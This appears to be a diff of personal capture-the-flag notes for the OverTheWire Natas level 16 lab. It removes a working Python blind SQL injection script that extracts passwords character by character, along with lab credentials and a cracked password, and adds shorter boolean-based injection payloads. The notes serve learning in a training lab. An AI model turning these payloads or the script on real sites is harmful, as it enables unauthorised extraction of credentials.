@@ -495,157 +495,22 @@ TTkaI7AWG4iDERztBcEyKV7kRXH1EZRB
 
 lvl 16:
 -----------
-started with or like injecting to
-find user name min & max lenghs
-
-" or (username like '_');# ==> user doesn't exist
-" or (username like '__');# ==> user doesn't exist
-" or (username like '___');# ==> user does exist !!!!
-" or (username like '____');# ==> user doesn't exist
-" or (username like '_____');# ==> user does exist
-....
-7 letters exists
-....
-users with 3, 5 & 7 letters exist
-->
-created a script that using another sqli
-and subquery i guess each and each character
-of existing rows in database
-->
-the script found 3 users:
-bob (3)
-alice (5)
-charlie (7)
-->
-import requests
-
-url = "http://natas15.natas.labs.overthewire.org/index.php"
-headers = {
-    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0",
-    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
-    "Accept-Language": "en-US,en;q=0.5",
-    "Accept-Encoding": "gzip, deflate, br",
-    "Content-Type": "application/x-www-form-urlencoded",
-    "Origin": "http://natas15.natas.labs.overthewire.org",
-    "DNT": "1",
-    "Authorization": "Basic bmF0YXMxNTpUVGthSTdBV0c0aURFUnp0QmNFeUtWN2tSWEgxRVpSQg==",
-    "Connection": "close",
-    "Referer": "http://natas15.natas.labs.overthewire.org/",
-    "Upgrade-Insecure-Requests": "1",
-}
-body = {
-    "username": None # payload goes here
-}
-
-lower_charset = "abcdefghijklmnopqrstuvwxyz"
-upper_charset = "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
-numbers_charset = "0123456789"
-#special_charset = "`~!@#$%^&*()-_=+[{]}\\|;:'\",<.>/?"
-all_charset = lower_charset + upper_charset + numbers_charset
-
-error_msg = ("This user doesn't exist", "Error in query")
-success_msg = "This user exists."
-
-                  
-def record_length_enum(column="", length=-1):
-    length_found = []
-
-    if (column == "" or length == -1):
-        return
+we have a user existence check in the database via SQL as follows:
+$query = "SELECT * from users where username=\"".$_REQUEST["username"]."\"";
     
-    for num in range(length):
-        if num == 0: continue
+attempted "admin"
+received "This user doesn`t exist."
 
-        # payload request
-        body["username"] = f"\"or ({column} like \'{'_' * num}');#"
-        print(body["username"])
-        response = requests.post(url, headers=headers, data=body).text
-        print(response)
+attempted "natas16"
+received "This user does exist."
 
-        if (success_msg in response):
-            length_found.append(num)
+attempted this payload to escape
+natas" AND PASSWORD IS NOT NULL;-- -
+received "This user does exist."
 
-    return length_found
-
-def record_enum(column="", lengths=[]):
-    if (column == "" and lengths == []): 
-        print("didnt supply column & record lengths list")
-        return
-
-    cracked = [''] * len(lengths) # new list with default value times len of existing list
-    position = 1 # substring length
-    isStartedCharSet = False
-    for curr_cracked in range(len(cracked)): # for every record being cracked
-        while (len(cracked[curr_cracked]) < lengths[curr_cracked]): # until we didnt finish cracking curr record
-            for curr_char in all_charset: # try every char in all of the charsets                
-                # payload request
-                body["username"] = f"natas16\" and (substring({column}, 1, {position}) like binary '{cracked[curr_cracked] + curr_char}%');#"
-                print(body["username"])
-                response = requests.post(url, headers=headers, data=body).text
-                print(response)
-                
-                if (success_msg in response):
-                    cracked[curr_cracked] += curr_char
-                    isStartedCharSet = False # if we get a success we didnt finish cracking yet
-                    break # we found a charcter now move to next position (/next character)
-
-                # infinite (character) loop break
-                if (not isStartedCharSet):
-                    isStartedCharSet = True
-                    last_charset_letter = all_charset[len(all_charset)-1]
-                # meaninig we started looping and restarted charset 
-                elif (curr_char == last_charset_letter and isStartedCharSet): 
-                    cracked[curr_cracked] = ''
-                    return cracked
-            position += 1
-        
-        position = 1 #after 1 successfull crack
-    return cracked
-
-
-# ------------------------------------------------
-# part 1 - blind sqli to find rows lenth
-# ------------------------------------------------
-
-# username_records_lengths = (record_length_enum("username", 50))
-# password_records_lengths  = (record_length_enum("password", 50))
-
-# print(f"found (username) rows: {len(username_records_lengths)}")
-# [print(f"row {row_num + 1}, record length {username_records_lengths[row_num]}") 
-# for row_num in range((len(username_records_lengths)))]
-
-# print(f"\nfound (password) rows: {len(password_records_lengths)}")
-# [print(f"row {row_num + 1}, record length {password_records_lengths[row_num]}") 
-# for row_num in range((len(password_records_lengths)))]
-
-
-# ------------------------------------------------
-# part 2 - blind sqli to crack rows (letter by letter)
-# ------------------------------------------------
-#print(record_enum("username", [3, 5, 7]))
-print(record_enum("password", [10, 32]))
-
-
-# ------------------------------------------------
-# part 3 - reconfigure payload
-# ------------------------------------------------
-
-# original payload
-#body["username"] = f"\"or (substring({column}, 1, {position}) = '{cracked[curr_cracked] + curr_char}');#"
-
-
-# like binary is case sensetive since it compares the binary
-#body["username"] = f"\" and (substring({column}, 1, {position}) like binary '{cracked[curr_cracked] + curr_char}%');#"
-
-
-# to filter only natas16 password
-#body["username"] = f"natas16\" and (substring({column}, 1, {position}) like binary '{cracked[curr_cracked] + curr_char}%');#"
-            
-# natas16 : TRD7iZrd5gATjj9PkPEuaOlfEjHqj32V
-
-
-
-
+attempted this payload to debug
+natas" AND PASSWORD IS NULL;-- -
+received "This user doesn`t exist."
 
 
 lvl 17:
